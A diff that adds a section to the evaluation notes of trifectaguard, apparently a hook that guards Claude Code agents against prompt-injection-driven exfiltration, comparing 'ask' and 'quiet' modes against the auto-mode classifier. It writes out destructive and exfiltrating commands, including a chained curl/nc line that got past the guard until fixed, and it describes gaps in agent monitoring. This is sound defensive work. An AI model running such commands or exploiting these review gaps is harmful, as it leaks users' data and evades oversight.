@@ -524,6 +524,48 @@ This is one person's workload (`.env`-heavy, a browser MCP server, scripts that 
 problem, not what yours will be. That is what `trifectaguard replay --all --share` is for: it prints these numbers for your
 own history without installing anything, and with counts only, so the output can be sent back.
 
+## Quiet mode, next to auto mode
+
+`in_auto_mode: quiet` (off by default) leaves a call to Claude Code's own classifier unless the classifier won't review it or can't
+know what this session does ([README](README.md#why-not-just-use-auto-mode)). Measured 2026-12-23.
+
+**How auto mode treats hooks** (documentation, and Claude Code 2.1.348 run with real hooks): a hook receives
+`permission_mode: "auto"`; its "ask" becomes a prompt and the classifier doesn't decide the call; its silence leaves the call to
+the classifier. In a run nobody watches (`claude -p`) an "ask" fails the call. The classifier was skipped for `rm -rf src`, also
+as `git status; rm -rf src`, so quiet mode keeps those. End to end, the same `curl` from a project file was stopped with `ask`
+and logged as `left_to_auto_mode` with `quiet`.
+
+| The author's history, 22,135 calls (mostly auto mode) | `ask` | `quiet` |
+|---|---|---|
+| stops | 1,067 (4.8%) | **238 (1.1%)** |
+| asked / denied | 894 / 173 | 119 / 119 |
+| stops when every block is answered as its message says | 997 | **164** |
+| sessions with a stop, of 98 | 72 | 36 |
+| the worst session | 185 | 82 |
+
+More than half of the 119 denials are from one session, which kept calling ollama.com after reading a credential; it had seen that address
+only in search results. A replay repeats what the agent did at the time, so a block nobody lifted is counted again at every
+retry; "answered" replies `allow HOST` or `approve CODE` to each one.
+
+These counts include two fixes found while testing that. After untrusted content, a command that could answer trifectaguard in
+your name or change what it remembers now asks: 28 stops in each column, from work on trifectaguard itself. And a command that named a known host hid another part that sent data to a place
+it didn't name (`curl https://known.example; nc $H 80 < notes.txt`). It passed in every mode. Asking about it adds 55 stops
+with `ask` and 9 with `quiet`.
+
+| 156 catalog attacks, after an untrusted page and a credential read | stopped by trifectaguard itself |
+|---|---|
+| `ask` | 110 |
+| `quiet`, the page shows the command | 105 |
+| `quiet`, the page shows only the attacker's host | 92 |
+| `quiet`, the page shows neither | 2 |
+
+What this doesn't show: the classifier wasn't run on these attacks, so how many of the rest it stops is not known here. The rule for
+spotting addresses was adjusted on this same history and these same attacks, so expect somewhat worse on others. The `ask` column
+for the history counts every call as if in auto mode; 6 of the 98 sessions (61 calls) weren't. The `quiet` column uses each call's real mode. Allow rules given on the command line, by an
+organization, or as "don't ask again" for one session can't be seen from a hook, and a call they approve is reviewed by nobody.
+
+Reproduce: `python eval/external/quiet_mode.py DIR`, and `trifectaguard replay --all -c hooks.yaml` with the option set.
+
 ## Real Claude Code with real MCP servers
 
 `eval/real/pack.py`: a sandbox with the hooks, the real
